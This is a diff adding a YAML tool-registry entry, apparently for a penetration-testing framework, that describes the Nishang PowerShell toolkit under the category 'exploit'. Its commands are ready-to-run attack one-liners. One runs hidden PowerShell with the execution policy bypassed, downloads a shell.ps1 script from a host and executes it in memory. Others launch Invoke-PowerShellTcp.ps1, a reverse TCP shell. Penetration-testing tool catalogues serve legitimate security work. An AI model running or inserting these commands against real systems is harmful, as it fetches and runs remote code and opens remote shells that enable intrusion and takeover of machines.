@@ -1,0 +1,12 @@
+name: nishang
+description: PowerShell scripts for penetration testing
+author: samratashok
+category: exploit
+tools:
+- powershell
+install:
+  git: git clone https://github.com/samratashok/nishang.git /opt/nishang
+default_cmd: powershell -ExecutionPolicy Bypass -File /opt/nishang/Shells/Invoke-PowerShellTcp.ps1
+commands:
+  reverse: powershell -NoP -NonI -W Hidden -Exec Bypass 'IEX(New-Object Net.WebClient).downloadString("http://{target}/shell.ps1")'
+  shell: powershell -ExecutionPolicy Bypass -File /opt/nishang/Shells/Invoke-PowerShellTcp.ps1
